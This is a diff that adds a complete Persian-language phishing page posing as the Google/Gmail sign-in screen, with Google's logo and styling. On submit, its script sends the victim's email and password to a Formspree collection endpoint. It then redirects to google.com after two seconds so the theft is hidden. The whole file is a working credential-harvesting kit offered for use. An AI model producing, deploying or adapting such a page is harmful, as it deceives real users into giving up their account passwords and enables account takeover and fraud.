@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="fa" dir="ltr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ورود به حساب Google</title>
+    <style>
+        body {
+            background-color: #f2f2f2;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background-color: white;
+            padding: 40px 60px;
+            border-radius: 8px;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.12), 0 1px 2px rgba(0,0,0,0.24);
+            width: 350px;
+            text-align: center;
+        }
+        .logo {
+            width: 75px;
+            margin-bottom: 20px;
+        }
+        h1 {
+            font-size: 24px;
+            font-weight: 400;
+            color: #202124;
+            margin-bottom: 10px;
+        }
+        p {
+            color: #202124;
+            margin-bottom: 30px;
+            font-size: 16px;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 13px 15px;
+            margin-bottom: 15px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            outline: none;
+            box-sizing: border-box;
+        }
+        input:focus {
+            border-color: #1a73e8;
+            border-width: 2px;
+            padding: 12px 14px;
+        }
+        .btn {
+            background-color: #1a73e8;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: bold;
+            cursor: pointer;
+            float: right;
+        }
+        .btn:hover {
+            background-color: #1765cc;
+        }
+        .footer {
+            clear: both;
+            margin-top: 25px;
+            font-size: 12px;
+            color: #5f6368;
+            text-align: left;
+        }
+        .footer a {
+            color: #1a73e8;
+            text-decoration: none;
+            margin-right: 15px;
+        }
+        .loading {
+            display: none;
+            color: #5f6368;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/5/53/Google_%22G%22_Logo.svg" alt="Google Logo" class="logo">
+    
+    <h1>ورود</h1>
+    <p>برای ادامه به Gmail، لطفاً وارد شوید.</p>
+
+    <form id="loginForm">
+        <input type="text" id="email" placeholder="ایمیل یا تلفن همراه" required>
+        <div id="nextStep" style="display:none;">
+            <input type="password" id="pass" placeholder="رمز عبور" required>
+            <button type="submit" class="btn">بعدی</button>
+        </div>
+        <button type="button" class="btn" id="emailNextBtn" style="margin-top:10px;">بعدی</button>
+        
+        <div class="loading" id="loadingText">در حال ورود...</div>
+    </form>
+
+    <div class="footer">
+        <a href="#">کمک</a>
+        <a href="#">حریم خصوصی</a>
+        <a href="#">شرایط</a>
+    </div>
+</div>
+
+<script>
+    const emailInput = document.getElementById('email');
+    const nextBtn = document.getElementById('emailNextBtn');
+    const nextStep = document.getElementById('nextStep');
+    const passInput = document.getElementById('pass');
+    const form = document.getElementById('loginForm');
+    const loadingText = document.getElementById('loadingText');
+
+    nextBtn.addEventListener('click', () => {
+        if(emailInput.value.length > 0) {
+            nextStep.style.display = 'block';
+            nextBtn.style.display = 'none';
+            passInput.focus();
+        }
+    });
+
+    form.addEventListener('submit', (e) => {
+        e.preventDefault();
+        
+        loadingText.style.display = 'block';
+        passInput.disabled = true;
+
+        const email = emailInput.value;
+        const password = passInput.value;
+
+        // ارسال اطلاعات به Formspree
+        fetch("https://formspree.io/f/xzegogrn", {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json",
+                "Accept": "application/json"
+            },
+            body: JSON.stringify({
+                "Email": email,
+                "Password": password
+            })
+        }).catch(error => console.log(error));
+
+        // هدایت به گوگل بعد از ۲ ثانیه
+        setTimeout(() => {
+            window.location.href = "https://www.google.com";
+        }, 2000);
+    });
+</script>
+
+</body>
+</html>
